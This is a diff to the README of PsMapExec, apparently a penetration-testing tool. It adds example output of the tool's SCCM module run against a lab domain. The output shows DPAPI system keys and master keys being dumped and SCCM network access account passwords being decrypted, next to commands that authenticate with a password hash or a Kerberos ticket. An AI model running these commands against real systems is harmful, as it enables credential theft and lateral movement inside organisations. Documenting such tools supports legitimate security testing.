@@ -1234,7 +1234,37 @@ PsMapExec WinRM -Targets "Servers" -Username [User] -Hash [Hash] -Module SCCM
 # WMI execution with Kerberos ticket authentication (Username not required)
 PsMapExec WMI -Targets "All" -Ticket [doI..] -Module SCCM
 ```
+> Example Output
+```
+PS > PsMapExec smb -Targets servers -Module sccm -ShowOutput
 
+SMB   10.2.10.10      DC01.ludus.domain           Windows Server 2022 Standard Evaluation   [*] NOT SCCM CLIENT
+SMB   10.2.10.14      sccm-mgmt.ludus.domain      Windows Server 2022 Standard Evaluation   [+] SUCCESS
+
+[+] Connecting to \\127.0.0.1\root\ccm\policy\Machine\ActualConfig
+
+[+]  DPAPI SYSTEM
+    full: 7468A655BE5B9D8AFB05866251389119506DE6092C2A269AE52DD08B3BFD6E0EC7361372E5BFB869
+     m/u: 7468A655BE5B9D8AFB05866251389119506DE609 / 2C2A269AE52DD08B3BFD6E0EC7361372E5BFB869
+
+[+] master key cache:
+    {3ba46d27-0d59-4ee4-96be-a1ccefe6036b}:F7624E9F780D77C799D60BE0EC7C4051036FAECD
+    {9c19c98d-c55d-491a-973f-0310a02edfa1}:91175FC0DDE056145177563A109A121F22A52913
+    {b37296da-3786-4418-be43-ea11c8532f4c}:EDA916CA9231BB03B9A066168701A4E8E9F81978
+    {83171779-27c2-4763-9200-5bfea3be01d0}:8233DAEEA7C51CF70B546D2DD163FF547A2B714A
+    {a201902b-ec3e-4c14-9f1a-ba17d3988e80}:F475E3789DA3467B7512A18E5FDD24DA6F12B3CC
+    {da0a32dd-5c22-405c-b5d8-93e2cfe2bd38}:19E146F2634D998C1D11D15199891716BB3D5416
+
+[+] Decrypting network access account credentials
+
+    Network Access Username: ludus\sccm_naa_2
+    Network Access Password: password123
+
+    Network Access Username: ludus\sccm_naa
+    Network Access Password: Password123
+
+< -- Snip -->
+```
 &nbsp;
 
 &nbsp;
